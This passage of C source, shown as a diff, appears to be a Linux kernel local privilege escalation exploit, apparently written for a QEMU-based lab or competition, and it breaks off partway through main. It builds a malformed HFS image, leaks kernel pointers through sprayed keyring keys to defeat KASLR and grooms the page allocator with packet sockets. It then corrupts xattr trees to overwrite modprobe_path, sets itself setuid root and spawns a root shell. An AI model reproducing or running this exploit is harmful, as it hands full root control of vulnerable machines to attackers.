+/* Function to decompress data using zlib with gzip format */
+int decompress_gzip(const unsigned char *src, size_t src_len, unsigned char **dest, size_t *dest_len)
+{
+    z_stream strm;
+    int ret;
+    size_t output_size = CHUNK;  /* Initial buffer size */
+
+    /* Allocate memory for the destination buffer */
+    *dest = malloc(output_size);
+    if (*dest == NULL) {
+        fprintf(stderr, "Memory allocation failed\n");
+        return Z_MEM_ERROR;
+    }
+
+    /* Initialize the zlib stream structure */
+    strm.zalloc = Z_NULL;
+    strm.zfree = Z_NULL;
+    strm.opaque = Z_NULL;
+    strm.avail_in = src_len;
+    strm.next_in = (unsigned char *)src;
+
+    /* Initialize the zlib stream for decompression in gzip mode */
+    /* 16 + MAX_WBITS enables gzip format */
+    ret = inflateInit2(&strm, 16 + MAX_WBITS);
+    if (ret != Z_OK) {
+        /* Clean up on failure */
+        free(*dest);
+        return ret;
+    }
+
+    /* Track total output size */
+    size_t total_out = 0;
+
+    do {
+        if (total_out + CHUNK > output_size) {
+            /* Resize the buffer if it's not big enough */
+            output_size += CHUNK;
+            unsigned char *new_dest = realloc(*dest, output_size);
+
+            if (new_dest == NULL) {
+                inflateEnd(&strm);
+                free(*dest);
+                fprintf(stderr, "Reallocation failed\n");
+                return Z_MEM_ERROR;
+            }
+            *dest = new_dest;
+        }
+
+        strm.avail_out = CHUNK;
+        strm.next_out = *dest + total_out;
+
+        /* Perform the decompression */
+        ret = inflate(&strm, Z_NO_FLUSH);
+        if (ret == Z_STREAM_ERROR) {
+            inflateEnd(&strm);
+            free(*dest);
+            fprintf(stderr, "Stream error during inflation\n");
+            return ret;
+        }
+        /* Update total output size */
+        total_out += CHUNK - strm.avail_out;
+    } while (ret != Z_STREAM_END);
+
+    /* Set the actual output length */
+    *dest_len = total_out;
+
+    /* Clean up */
+    inflateEnd(&strm);
+    return Z_OK;
+}
+
+int prepare_filesystem(void (*hfs_mutator)(unsigned char *, size_t, uint64_t), char *hfs_filename, uint64_t kaslr_base)
+{
+    unsigned char *compressed_data = vanilla_hfs_bin;
+    size_t compressed_size = vanilla_hfs_bin_len;
+
+    /* Output buffer */
+    unsigned char *decompressed = NULL;
+    size_t decompressed_len = 0;
+
+    /* Decompress 3 times */
+    for (int i = 0; i < 3; i++) {
+        if (decompress_gzip(compressed_data, compressed_size, &decompressed, &decompressed_len) != Z_OK) {
+            fprintf(stderr, "Decompression failed at iteration %d\n", i + 1);
+            return 1;
+        }
+        /* For the next round, the output becomes the input */
+        compressed_size = decompressed_len;
+        /* Reuse the decompressed data as input */
+        compressed_data = decompressed;
+    }
+    printf("[+] Decompressed size: 0x%lx\n", decompressed_len);
+
+    hfs_mutator(decompressed, decompressed_len, kaslr_base);
+
+    FILE *file = fopen(hfs_filename, "wb");
+    size_t written = fwrite(decompressed, sizeof(unsigned char), decompressed_len, file);
+
+    if (written != decompressed_len) {
+        perror("Failed to write the buffer to the file");
+        fclose(file);
+        exit(EXIT_FAILURE);
+    }
+    fclose(file);
+
+    /* Free the allocated memory */
+    free(decompressed);
+
+    return 0;
+}
+
+long long get_precise_time(void)
+{
+    struct timespec ts;
+
+    clock_gettime(CLOCK_REALTIME, &ts);
+    long long milliseconds_since_epoch =
+                (long long)(ts.tv_sec) * 1000 + (long long)(ts.tv_nsec) / 1000000;
+    return milliseconds_since_epoch;
+}
+
+/* Function to check if a pointer is a valid kernel pointer within the KASLR range */
+bool is_valid_pointer(uint64_t ptr)
+{
+/*    if (ptr >= KERNEL_BASE_LOWER && ptr <= KERNEL_BASE_UPPER)
+ *        printf("Valid pointer: %lx\n", ptr);
+ */
+    return (ptr >= KERNEL_BASE_LOWER && ptr <= KERNEL_BASE_UPPER);
+}
+
+/* Function to extract a 64-bit pointer from a byte buffer at a given position */
+uint64_t extract_pointer(uint8_t *buffer, int pos)
+{
+    uint64_t ptr = 0;
+
+    for (int i = 0; i < 8; i++) {
+        /* Extract 8 bytes as a 64-bit pointer */
+        ptr |= ((uint64_t)buffer[pos + i] << (i * 8));
+    }
+    return ptr;
+}
+
+/* Function to search for pointer triples and calculate KASLR base */
+void find_pointer_triples(uint8_t *buffer, int buffer_size, int *success, uint64_t *kaslr_base_out)
+{
+    for (int i = 0; i < buffer_size - 8; i++) {
+        /* Extract the first pointer */
+        uint64_t first_ptr = extract_pointer(buffer, i);
+
+        if (!is_valid_pointer(first_ptr))
+            /* Skip invalid pointers */
+            continue;
+
+
+        /* Extract the second pointer at the offset */
+        int second_ptr_pos = i + OFFSET_2ND_PTR;
+
+        if (second_ptr_pos + 8 > buffer_size)
+            continue;
+
+        uint64_t second_ptr = extract_pointer(buffer, second_ptr_pos);
+
+        if (!is_valid_pointer(second_ptr))
+            continue;
+
+
+        /* Extract the third pointer at the next offset */
+        int third_ptr_pos = second_ptr_pos + OFFSET_3RD_PTR - OFFSET_2ND_PTR;
+
+        if (third_ptr_pos + 8 > buffer_size)
+            continue;
+
+        uint64_t third_ptr = extract_pointer(buffer, third_ptr_pos);
+
+        if (!is_valid_pointer(third_ptr))
+            continue;
+
+        /* Calculate the differences */
+        int64_t diff_first = first_ptr - BASE_ADDR_FIRST;
+        int64_t diff_second = second_ptr - BASE_ADDR_SECOND;
+        int64_t diff_third = third_ptr - BASE_ADDR_THIRD;
+
+        printf("\n[+] Pointer triple found at byte offset %x:\n", i);
+        printf("\tFirst pointer:  0x%lx (Difference: 0x%lx)\n", first_ptr, diff_first);
+        printf("\tSecond pointer: 0x%lx (Difference: 0x%lx)\n", second_ptr, diff_second);
+        printf("\tThird pointer:  0x%lx (Difference: 0x%lx)\n", third_ptr, diff_third);
+
+        /* If all three differences match, calculate the KASLR base */
+        if (diff_first == diff_second && diff_first == diff_third) {
+            uint64_t kaslr_base = diff_first + KERNEL_BASE;
+
+            printf("\n[+] KASLR base: 0x%lx\n", kaslr_base);
+            *success = 1;
+            *kaslr_base_out = kaslr_base;
+
+            /* Stop once we find the KASLR base */
+            return;
+        }
+    }
+}
+
+
+sem_t *make_semaphore(int initial){
+    int shm = shmget(IPC_PRIVATE, sizeof(sem_t), IPC_CREAT | 0666);
+
+    sem_t *semaphore = shmat(shm, NULL, 0);
+    sem_init(semaphore, 1, initial);
+    return semaphore;
+}
+
+void set_cpu_affinity(int cpu_n, pid_t pid)
+{
+    cpu_set_t set;
+
+    CPU_ZERO(&set);
+    CPU_SET(cpu_n, &set);
+
+    if (sched_setaffinity(pid, sizeof(set), &set) < 0)
+        do_error_exit("sched_setaffinity");
+}
+
+void unshare_setup(void)
+{
+    char edit[0x100];
+    int tmp_fd;
+
+    unshare(CLONE_NEWNS | CLONE_NEWUSER | CLONE_NEWNET);
+
+    tmp_fd = open("/proc/self/setgroups", O_WRONLY);
+    write(tmp_fd, "deny", strlen("deny"));
+    close(tmp_fd);
+
+    tmp_fd = open("/proc/self/uid_map", O_WRONLY);
+    snprintf(edit, sizeof(edit), "0 %d 1", getuid());
+    write(tmp_fd, edit, strlen(edit));
+    close(tmp_fd);
+
+    tmp_fd = open("/proc/self/gid_map", O_WRONLY);
+    snprintf(edit, sizeof(edit), "0 %d 1", getgid());
+    write(tmp_fd, edit, strlen(edit));
+    close(tmp_fd);
+}
+
+
+void unshare_setup_xattr(uid_t uid, gid_t gid)
+{
+    int temp, ret;
+    char edit[0x100];
+
+    ret = unshare(CLONE_NEWNS | CLONE_NEWUSER);
+    if (ret < 0)
+        do_error_exit("unshare");
+
+    temp = open("/proc/self/setgroups", O_WRONLY);
+    write(temp, "deny", strlen("deny"));
+    close(temp);
+
+    temp = open("/proc/self/uid_map", O_WRONLY);
+    snprintf(edit, sizeof(edit), "0 %d 1\n", uid);
+    write(temp, edit, strlen(edit));
+    close(temp);
+
+    temp = open("/proc/self/gid_map", O_WRONLY);
+    snprintf(edit, sizeof(edit), "0 %d 1\n", gid);
+    write(temp, edit, strlen(edit));
+    close(temp);
+
+    ret = mount("none", "/", NULL, MS_REC | MS_PRIVATE, NULL);
+    if (ret < 0)
+        perror("mount root");   
+}
+
+void write_file(char *path, char *buf, int size)
+{
+    int fd = open(path, O_RDWR|O_CREAT);
+
+    write(fd, buf, size);
+    close(fd);
+}
+
+void prepare_mounts(void)
+{
+    system("mkdir /tmp/mnt0");
+    system("mkdir /tmp/mnt1");  
+    system("mkdir /tmp/mnt2");  
+}
+
+
+void prepare_tmpfs(void)
+{
+    system("mkdir /tmp/tmpfs");
+    system("mount -t tmpfs -o size=50M none /tmp/tmpfs");
+
+    write_file("/tmp/tmpfs/xattr_node", "data", 0x4);
+    write_file("/tmp/tmpfs/xattr_node_2", "data", 0x4);
+    write_file("/tmp/tmpfs/xattr_node_3", "data", 0x4);
+}
+
+void unlink_xattr(int id)
+{
+    char xattr_name[XATTR_NAME_MAX_SIZE];
+
+    snprintf(xattr_name, XATTR_NAME_MAX_SIZE, "security.%d", id);
+    removexattr("/tmp/tmpfs/xattr_node", xattr_name);
+}
+
+void spray_xattr(void)
+{
+    char xattr_name[XATTR_NAME_MAX_SIZE];
+    char xattr_value[XATTR_NAME_MAX_SIZE];
+
+    int base_nodes[] = {7, 3, 11, 1, 5, 9, 13};
+    int leaf_nodes[] = {0, 2, 4, 6, 8, 10, 12, 14};
+    int base_size = sizeof(base_nodes) / sizeof(base_nodes[0]);
+    int leaf_size = sizeof(leaf_nodes) / sizeof(leaf_nodes[0]);
+
+    for (int i = 100; i < 111; i++) {
+        snprintf(xattr_value, XATTR_NAME_MAX_SIZE, "attilaszia-%d%512d", i, i);
+        snprintf(xattr_name, XATTR_NAME_MAX_SIZE, "security.%d", i);
+        setxattr("/tmp/tmpfs/xattr_node_3", xattr_name, xattr_value, strlen(xattr_value), 0);
+    }
+
+
+    for (int i = 0; i < base_size; i++) {
+        snprintf(xattr_value, XATTR_NAME_MAX_SIZE, "attilaszia-%d%512d", base_nodes[i], base_nodes[i]);
+        snprintf(xattr_name, XATTR_NAME_MAX_SIZE, "security.%02d", base_nodes[i]);
+        setxattr("/tmp/tmpfs/xattr_node", xattr_name, xattr_value, strlen(xattr_value), 0);
+    }
+
+    for (int i = 0; i < leaf_size; i++) {
+        snprintf(xattr_value, XATTR_NAME_MAX_SIZE, "attilaszia-%d%512d", leaf_nodes[i], leaf_nodes[i]);
+        snprintf(xattr_name, XATTR_NAME_MAX_SIZE, "security.%02d", leaf_nodes[i]);
+        setxattr("/tmp/tmpfs/xattr_node", xattr_name, xattr_value, strlen(xattr_value), 0);
+    }
+}
+
+void spray_xattr_two(void)
+{
+    char xattr_name[XATTR_NAME_MAX_SIZE];
+    char xattr_value[XATTR_NAME_MAX_SIZE];
+
+    int base_nodes[] = {7, 3, 11, 1, 5, 9, 13};
+    int leaf_nodes[] = {0, 2, 4, 6, 8, 10, 12, 14};
+    int base_size = sizeof(base_nodes) / sizeof(base_nodes[0]);
+    int leaf_size = sizeof(leaf_nodes) / sizeof(leaf_nodes[0]);
+
+
+    for (int i = 200; i < 211; i++) {
+        snprintf(xattr_value, XATTR_NAME_MAX_SIZE, "attilaszia-%d%512d", i, i);
+        snprintf(xattr_name, XATTR_NAME_MAX_SIZE, "security.%d", i);
+        setxattr("/tmp/tmpfs/xattr_node_3", xattr_name, xattr_value, strlen(xattr_value), 0);
+    }
+
+    for (int i = 0; i < base_size; i++) {
+        snprintf(xattr_value, XATTR_NAME_MAX_SIZE, "attilaszia-%d%512d", base_nodes[i], base_nodes[i]);
+        snprintf(xattr_name, XATTR_NAME_MAX_SIZE, "security.%02d", base_nodes[i]);
+        setxattr("/tmp/tmpfs/xattr_node_2", xattr_name, xattr_value, strlen(xattr_value), 0);
+    }
+
+    for (int i = 0; i < leaf_size; i++) {
+        snprintf(xattr_value, XATTR_NAME_MAX_SIZE, "attilaszia-%d%512d", leaf_nodes[i], leaf_nodes[i]);
+        snprintf(xattr_name, XATTR_NAME_MAX_SIZE, "security.%02d", leaf_nodes[i]);
+        setxattr("/tmp/tmpfs/xattr_node_2", xattr_name, xattr_value, strlen(xattr_value), 0);
+    }
+}
+
+char *read_modprobe_content(void) 
+{
+    FILE *file;
+    char buffer[BUFFER_SIZE];
+    char *content;
+
+    file = fopen(MODPROBE_PATH, "r");
+    if (file == NULL) {
+        perror("Failed to open /proc/sys/kernel/modprobe");
+        return NULL;
+    }
+    if (fgets(buffer, sizeof(buffer), file) == NULL) {
+        perror("Failed to read from /proc/sys/kernel/modprobe");
+        fclose(file);
+        return NULL;
+    }   
+    content = (char*)malloc(strlen(buffer) + 1);
+    if (content == NULL) {
+        perror("Failed to allocate memory");
+        fclose(file);
+        return NULL;
+    }
+    strcpy(content, buffer);    
+    fclose(file);   
+
+    size_t len = strlen(content);
+
+    if (len > 0 && content[len - 1] == '\n') {
+        content[len - 1] = '\0';
+    }
+
+    return content;
+}
+
+int check_modprobe(void)
+{
+    const char *fixed_string = "/sbin/modprobe";
+
+    usleep(100000);
+
+    char *modprobe_content = read_modprobe_content();
+    if (modprobe_content != NULL) {
+        printf("[+] modprobe: %s\n", modprobe_content);
+            return strcmp(modprobe_content, fixed_string);
+        }   
+    else {
+        do_error_exit("check_modprobe couldn't read modprobe content");
+    }
+}
+
+int check_modprobe_final(void)
+{
+    const char *fixed_string = "/tmp/bgp";
+
+    usleep(100000);
+
+    char *modprobe_content = read_modprobe_content();
+    if (modprobe_content != NULL) {
+        printf("[+] modprobe: %s\n", modprobe_content);
+            return !strncmp(modprobe_content, fixed_string, 8);
+        }   
+    else {
+        do_error_exit("check_modprobe couldn't read modprobe content");
+    }
+}
+
+
+
+void check_for_modprobe_overwrite_one(void){
+    char xattr_name[XATTR_NAME_MAX_SIZE];
+    char xattr_value[XATTR_NAME_MAX_SIZE];
+
+    int redblack[] = {0, 2, 4, 6, 8, 10, 12, 14};
+
+    int success = false;
+
+    printf("[+] Checking for xattr corruptions\n");
+
+    int array_size = sizeof(redblack) / sizeof(redblack[0]);
+    for (int i = 0; i < array_size; i++) {              
+        snprintf(xattr_name, XATTR_NAME_MAX_SIZE, "security.%02d", redblack[i]);
+        printf("[+] current xattr to delete: %s\n", xattr_name);
+
+        /* rbtree __rb_change_child should happen here */
+        removexattr("/tmp/tmpfs/xattr_node", xattr_name);
+
+        if (check_modprobe()) {
+            printf("[+] Successfully corrupted modprobe path #1\n");            
+            fflush(stdout);
+
+            system("cat /proc/sys/kernel/modprobe");            
+            success = true;
+            sleep(1);
+            break;
+        }
+    }
+    if (!success){
+        sleep(1);
+        do_error_exit("Couldn't overwrite first part of modprobe");     
+    }
+
+}
+
+void check_for_modprobe_overwrite_two(void){
+    char xattr_name[XATTR_NAME_MAX_SIZE];
+    char xattr_value[XATTR_NAME_MAX_SIZE];
+
+    int redblack[] = {0, 2, 4, 6, 8, 10, 12, 14};
+
+    int success = false;
+
+    printf("[+] Checking for xattr corruptions\n");
+
+    int array_size = sizeof(redblack) / sizeof(redblack[0]);
+    for (int i = 0; i < array_size; i++) {              
+        snprintf(xattr_name, XATTR_NAME_MAX_SIZE, "security.%02d", redblack[i]);
+        printf("[+] current xattr to delete: %s\n", xattr_name);
+
+        /* rbtree __rb_change_child should happen here */
+        removexattr("/tmp/tmpfs/xattr_node_2", xattr_name);
+
+        if (check_modprobe_final()) {
+            printf("[+] Successfully corrupted modprobe path #2\n");            
+            fflush(stdout);
+
+            system("cat /proc/sys/kernel/modprobe");            
+            success = true;
+            sleep(5);
+            break;
+        }
+    }
+    if (!success){
+        sleep(1);
+        do_error_exit("Couldn't overwrite modprobe");       
+    }
+
+}
+
+void trigger_oob(void)
+{
+    key_serial_t *id_buffer;
+
+    id_buffer = spray_keyring(SPRAY_KEY_SIZE, SPRAY_KEY_SIZE_INIT);
+
+    spray_tty_struct(SPRAY_TTY_SIZE);
+
+    char *attr_value = "dummy";
+    int result = setxattr("/tmp/mnt0/hacked_node", "user.1", attr_value, strlen(attr_value), 0);
+
+    if (result != 0)
+        do_error_exit("setxattr attempt on vuln fs");
+
+    kaslr_base_recovered = get_keyring_leak(id_buffer, (uint32_t)SPRAY_KEY_SIZE);
+    sleep(1);
+
+    release_keys(id_buffer, SPRAY_KEY_SIZE);
+}
+
+void trigger_oob_xattr(void)
+{
+    char *attr_value = "dummy";
+    int result = setxattr("/tmp/mnt1/hacked_node", "user.1", attr_value, strlen(attr_value), 0);
+
+    if (result != 0)
+        do_error_exit("setxattr attempt on vuln fs");   
+}
+
+void trigger_oob_xattr_two(void)
+{
+    char *attr_value = "dummy";
+    int result = setxattr("/tmp/mnt2/hacked_node", "user.1", attr_value, strlen(attr_value), 0);
+
+    if (result != 0)
+        do_error_exit("setxattr attempt on vuln fs");   
+}
+
+
+/* Function to monitor /proc/contig_alloc_info */
+void *monitor_function(void *arg)
+{
+    int consecutive_ones = 0;
+
+    const int required_consecutive = 10;
+    /* 0.1 seconds in microseconds */
+    const useconds_t interval = 100000;
+
+    while (1) {
+        char buffer[128];
+        FILE *file;
+
+        /* Open the file for reading */
+        file = fopen("/proc/contig_alloc_info", "r");
+        if (file == NULL) {
+            perror("Failed to open /proc/contig_alloc_info");
+            pthread_exit(NULL);
+        }
+
+        /* Read a line from the file */
+        if (fgets(buffer, sizeof(buffer), file) != NULL) {
+            int value;
+            char timestamp[64];
+
+            /* Parse the timestamp and value */
+            if (sscanf(buffer, "%s %d", timestamp, &value) == 2) {
+                if (value == 1) {
+                    consecutive_ones++;
+                    if (consecutive_ones == required_consecutive) {
+                        printf("Value is 1 for %d consecutive checks at %s\n", required_consecutive, timestamp);
+                        printf("UNIX timestamp at side-channel trigger: %lld\n", get_precise_time());
+                        // trigger_oob();
+                    }
+                } else {
+                    /* Reset the counter if value is not 1 */
+                    consecutive_ones = 0;
+                }
+            } else {
+                fprintf(stderr, "Failed to parse the line: %s", buffer);
+            }
+        } else {
+            fprintf(stderr, "Failed to read from /proc/contig_alloc_info\n");
+        }
+
+        fclose(file);
+
+        usleep(interval);
+    }
+    return NULL;
+}
+
+void print_contiginfo(void)
+{
+    char buffer[128];
+    FILE *pipe;
+
+    pipe = popen("cat /proc/contig_alloc_info", "r");
+    if (pipe == NULL) {
+        do_error_exit("popen failed");
+    return;
+    }
+
+    while (fgets(buffer, sizeof(buffer), pipe) != NULL)
+        printf("%s", buffer);
+
+    pclose(pipe);
+}
+
+void print_buddyinfo(void)
+{
+    char buffer[128];
+    FILE *pipe;
+
+    pipe = popen("cat /proc/buddyinfo", "r");
+    if (pipe == NULL)
+        do_error_exit("popen failed");
+
+    while (fgets(buffer, sizeof(buffer), pipe) != NULL)
+        printf("%s", buffer);
+
+    pclose(pipe);
+}
+
+/* pipe for cmd communication */
+int cmd_pipe_req[2], cmd_pipe_reply[2];
+
+/* create a socket and alloc pages, return the socket fd */
+int create_socket_and_alloc_pages(unsigned int size, unsigned int nr)
+{
+    struct tpacket_req req;
+    int socket_fd, version;
+    int ret;
+
+    socket_fd = socket(AF_PACKET, SOCK_RAW, PF_PACKET);
+    if (socket_fd < 0) {
+        printf("[-] failed at socket(AF_PACKET, SOCK_RAW, PF_PACKET)\n");
+        ret = socket_fd;
+        goto err_out;
+    }
+
+    version = TPACKET_V1;
+    ret = setsockopt(socket_fd, SOL_PACKET, PACKET_VERSION,
+                     &version, sizeof(version));
+    if (ret < 0) {
+        printf("[-] failed at setsockopt(PACKET_VERSION)\n");
+        goto err_setsockopt;
+    }
+
+    memset(&req, 0, sizeof(req));
+    req.tp_block_size = size;
+    req.tp_block_nr = nr;
+    req.tp_frame_size = 0x1000;
+    req.tp_frame_nr = (req.tp_block_size * req.tp_block_nr) / req.tp_frame_size;
+
+    ret = setsockopt(socket_fd, SOL_PACKET, PACKET_TX_RING, &req, sizeof(req));
+    if (ret < 0) {
+        printf("[-] failed at setsockopt(PACKET_TX_RING)\n");
+        goto err_setsockopt;
+    }
+
+    return socket_fd;
+
+err_setsockopt:
+    close(socket_fd);
+err_out:
+    return ret;
+}
+
+/* the parent process should call it to send command of allocation to child */
+int alloc_page(int idx, unsigned int size, unsigned int nr)
+{
+    struct pgv_page_request req = {
+        .idx = idx,
+        .cmd = CMD_ALLOC_PAGE,
+        .size = size,
+        .nr = nr,
+    };
+    int ret;
+
+    write(cmd_pipe_req[1], &req, sizeof(struct pgv_page_request));
+    read(cmd_pipe_reply[0], &ret, sizeof(ret));
+
+    return ret;
+}
+
+int exit_child(void) {
+    struct pgv_page_request req = {     
+        .cmd = CMD_EXIT
+    };
+    int ret;
+
+    write(cmd_pipe_req[1], &req, sizeof(struct pgv_page_request));
+    read(cmd_pipe_reply[0], &ret, sizeof(ret));
+
+    return ret; 
+}
+
+/* the parent process should call it to send command of freeing to child */
+int free_page(int idx)
+{
+    struct pgv_page_request req = {
+        .idx = idx,
+        .cmd = CMD_FREE_PAGE,
+    };
+    int ret;
+
+    write(cmd_pipe_req[1], &req, sizeof(req));
+    read(cmd_pipe_reply[0], &ret, sizeof(ret));
+
+    usleep(10000);
+
+    return ret;
+}
+
+void spray_cmd_handler(void)
+{
+    struct pgv_page_request req;
+    int socket_fd[PGV_PAGE_NUM];
+    int ret;
+
+    /* Create an isolated namespace*/
+    unshare_setup();
+
+    /* Handle requests */
+    do {
+        read(cmd_pipe_req[0], &req, sizeof(req));
+
+        if (req.cmd == CMD_ALLOC_PAGE) {
+            ret = create_socket_and_alloc_pages(req.size, req.nr);
+            socket_fd[req.idx] = ret;
+        } else if (req.cmd == CMD_FREE_PAGE) {
+            ret = close(socket_fd[req.idx]);
+        } else if (req.cmd == CMD_EXIT) {
+            ret = 0;
+            write(cmd_pipe_reply[1], &ret, sizeof(ret));
+            printf("[+] Exiting\n");
+            break;          
+        } else {            
+            printf("[-] invalid request: %d\n", req.cmd);
+        }
+
+        write(cmd_pipe_reply[1], &ret, sizeof(ret));
+    } while (req.cmd != CMD_EXIT);
+
+    printf("[+] Finished command handler\n");
+    _exit(0);
+}
+
+pid_t prepare_pgv_system(void)
+{
+    pid_t pid;
+    /* Pipe for pgv */
+    pipe(cmd_pipe_req);
+    pipe(cmd_pipe_reply);
+
+    /* Child process for pages spray */
+    pid = fork();
+    if (!pid)
+        spray_cmd_handler();
+    else {
+        printf("[+] Kicked off spray process %d\n", pid);
+        return pid;
+    }
+}
+
+/* Spray pages in different size for various usages and trigger first OOB */
+void prepare_pgv_pages_cross_oob(void)
+{
+#ifdef DEBUG_CROSSCACHE
+    print_contiginfo();
+    print_buddyinfo();
+#endif    
+    /*
+     * We want a more clear and continuous memory there, which require us to
+     * make the noise less in allocating order-3 pages.
+     * So we pre-allocate the pages for those noisy objects there.
+     */
+    puts("[*] spray pgv order-0 pages...");
+    for (int i = 0; i < PGV_1PAGE_SPRAY_NUM; i++) {
+        if (alloc_page(i, 0x1000, 1) < 0)
+            printf("[-] failed to create %d socket for pages spraying!\n", i);
+    }
+#ifdef DEBUG_CROSSCACHE
+    print_contiginfo();
+    print_buddyinfo();
+#endif    
+
+
+    puts("[*] spray pgv order-1 pages...");
+    for (int i = 0; i < PGV_1PAGE_SPRAY_NUM; i++) {
+        if (alloc_page(i, 0x1000 * 2, 1) < 0)
+            printf("[-] failed to create %d socket for pages spraying!\n", i);
+    }
+
+#ifdef DEBUG_CROSSCACHE
+    print_contiginfo();
+    print_buddyinfo();
+#endif
+    puts("[*] spray pgv order-2 pages...");
+    for (int i = 0; i < PGV_4PAGES_SPRAY_NUM; i++) {
+        if (i == 2) {
+            /* This looks arbitrary AF, but I made a bunch of measurements and undergrad level stats that support it */
+            usleep(166000);
+
+            printf("[+] UNIX timestamp at page-2 splitting: %lld\n", get_precise_time());
+            trigger_oob();
+        }
+
+        if (alloc_page(PGV_4PAGES_START_IDX + i, 0x1000 * 4, 1) < 0)
+            printf("[-] failed to create %d socket for pages spraying!\n", i);
+    }
+
+#ifdef DEBUG_CROSSCACHE
+    print_contiginfo();
+    print_buddyinfo();
+#endif
+
+    /* Spray 8 pages for page-level heap fengshui */
+    puts("[*] spray pgv order-3 pages...");
+    for (int i = 0; i < PGV_8PAGES_SPRAY_NUM; i++) {
+        /* A socket need 1 obj: sock_inode_cache, 19 objs for 1 slub on 4 page*/
+        if (i % 19 == 0)
+            free_page(pgv_4pages_start_idx++);
+
+        /* A socket need 1 dentry: dentry, 21 objs for 1 slub on 1 page */
+        if (i % 21 == 0)
+            free_page(pgv_1page_start_idx += 2);
+
+        /* A pgv need 1 obj: kmalloc-8, 512 objs for 1 slub on 1 page*/
+        if (i % 512 == 0)
+            free_page(pgv_1page_start_idx += 2);
+
+        if (alloc_page(PGV_8PAGES_START_IDX + i, 0x1000 * 8, 1) < 0)
+            printf("[-] failed to create %d socket for pages spraying!\n", i);
+    }
+#ifdef DEBUG_CROSSCACHE    
+    print_contiginfo();
+    print_buddyinfo();
+#endif    
+}
+
+uint64_t parse_leak(uint8_t *buffer, uint32_t buffer_size)
+{
+    int success;
+    uint64_t kaslr_base_found;
+/*
+    for (uint32_t i = 0; i < buffer_size; i++)
+        printf("%02x", buffer[i]);
+    printf("\n");
+*/    
+    success = 0;
+
+    /* Process the buffer to find pointer triples and calculate KASLR base */
+    find_pointer_triples(buffer, buffer_size, &success, &kaslr_base_found);
+    if (!success)
+        do_error_exit("Could not recover KASLR base\n");
+
+    return kaslr_base_found;
+}
+
+void spray_tty_struct(int max)
+{
+    int spray[100];
+
+    printf("[+] Spraying tty_structs\n");
+
+    for (int i = 0; i < max; i++) {
+        spray[i] = open("/dev/ptmx", O_RDONLY | O_NOCTTY);
+    }
+}
+
+
+key_serial_t *spray_keyring(uint32_t spray_size, uint32_t offset)
+{
+    char key_desc[KEY_DESC_MAX_SIZE];
+    key_serial_t *id_buffer = calloc(spray_size, sizeof(key_serial_t));
+
+    if (id_buffer == NULL)
+        do_error_exit("calloc");
+
+    printf("[+] Spraying keys...");
+    for (uint32_t i = 0; i < spray_size; i++) {     
+        snprintf(key_desc, KEY_DESC_MAX_SIZE, "attilaszia-%d%498d", offset + i, offset + i);
+
+        id_buffer[i] = add_key("user", key_desc, key_desc, strlen(key_desc), KEY_SPEC_PROCESS_KEYRING);
+        if (id_buffer[i] < 0)
+            do_error_exit("add_key");
+    }
+    printf("done\n");
+
+    return id_buffer;
+}
+
+uint64_t get_keyring_leak(key_serial_t *id_buffer, uint32_t id_buffer_size)
+{
+    uint8_t buffer[USHRT_MAX] = {0};
+    int32_t keylen;
+
+    printf("[+] Checking sprayed keys for corruption\n");
+    for (uint32_t i = 0; i < id_buffer_size; i++) {
+
+        keylen = keyctl(KEYCTL_READ, id_buffer[i], (long)buffer, USHRT_MAX, 0);
+
+        if (keylen < 0)
+            continue;
+
+        if (keylen > 1024) {
+            printf("[+] Found corrupted key, triggering infoleak\n");
+            return parse_leak(buffer, keylen);
+        }
+    }
+    return 0;
+}
+
+void release_keys(key_serial_t *id_buffer, uint32_t id_buffer_size)
+{
+    printf("[+] Releasing %d keys\n", id_buffer_size);
+
+    for (uint32_t i = 0; i < id_buffer_size; i++) {
+        if (keyctl(KEYCTL_REVOKE, id_buffer[i], 0, 0, 0) < 0)
+            perror("keyctl(KEYCTL_REVOKE)");
+        if (keyctl(KEYCTL_UNLINK, id_buffer[i], KEY_SPEC_PROCESS_KEYRING, 0, 0) < 0)
+            perror("keyctl(KEYCTL_UNLINK)");
+    }
+
+    free(id_buffer);
+}
+
+
+int qemu_mount_oracle(char *file_path, char *loop_device_path, char *mount_point)
+{
+    char command[1024];
+    snprintf(command, sizeof(command), "/qemu_oracle mount %s %s %s", file_path, loop_device_path, mount_point);
+    system(command);
+
+    return 0;
+}
+
+int qemu_umount_oracle(char *file_path, char *loop_device_path, char *mount_point)
+{
+    char command[1024];
+    snprintf(command, sizeof(command), "/qemu_oracle unmount %s %s %s", file_path, loop_device_path, mount_point);
+    system(command);
+
+    return 0;
+}
+
+void set_myself_suid(char *my_path)
+{
+    char *script = malloc(0x200);
+    char *modprobe_path = read_modprobe_content();
+
+    sprintf(script, "#!/bin/bash\nchown root:root %s\nchmod u+s %s\n", my_path, my_path);   
+    write_file(modprobe_path, script, strlen(script));
+
+    sprintf(script, "chmod 700 %s\n", modprobe_path);
+    system(script);
+
+    write_file("/tmp/z", "\xff\xff\xff\xff\xff\xff\0", 6);
+    system("chmod 700 /tmp/z");
+
+    // Trigger modprobe_path
+    system("/tmp/z 2>/dev/null");
+    printf("[+] setuid bit set\n");
+}
+
+int main(char *argc, char **argv)
+{
+    key_serial_t *id_buffer;
+    char *xattr_target_filename;
+    struct write4_payload payload;
+    pthread_t monitor_thread;
+    pid_t pid;
+    int status; 
+
+/* Root shell part */    
+    uid_t euid = geteuid(); 
+
+    if (euid == 0)
+    {
+        // Got root!
+        printf("[+] Popping root shell, courtesy of @4ttil4sz1a\n");
+
+        setuid(0);
+        setgid(0);
+        char *args[] = {"/bin/sh", NULL};
+        execve("/bin/sh", args, NULL);
+
+        return 0;
+    }   
+
+        char *dir_path = malloc(0x200);
+    getcwd(dir_path, 0x200);
+    char *path = malloc(PATH_MAX);
+    readlink("/proc/self/exe", path, PATH_MAX - 1);
+    printf("[+] Running at %s\n", path);
+
+
+    sem_t *sem_pop_shell = make_semaphore(0);
+
+    if(!fork()){
+            sem_wait(sem_pop_shell);
+            char *args[] = {path, NULL};
+            execve(path, args, NULL);
+        }
+
+/* Initialization */    
+
+    set_cpu_affinity(0, 0);
+
+    printf("[+] Running as UID=%d, GID=%d\n", getuid(), getgid());
+
+    prepare_mounts();
+
+/* KASLR leak part */    
+
+    prepare_filesystem(hack_hfs_keyring, "/tmp/malformed_ring.raw", 0);
+
+    qemu_mount_oracle("/tmp/malformed_ring.raw", "/dev/loop1", "/tmp/mnt0/");
+
+
+#ifdef DEBUG_CROSSCACHE
+    if (pthread_create(&monitor_thread, NULL, monitor_function, NULL) != 0)
+        do_error_exit("Failed to create the monitor thread");
+#endif
+
+
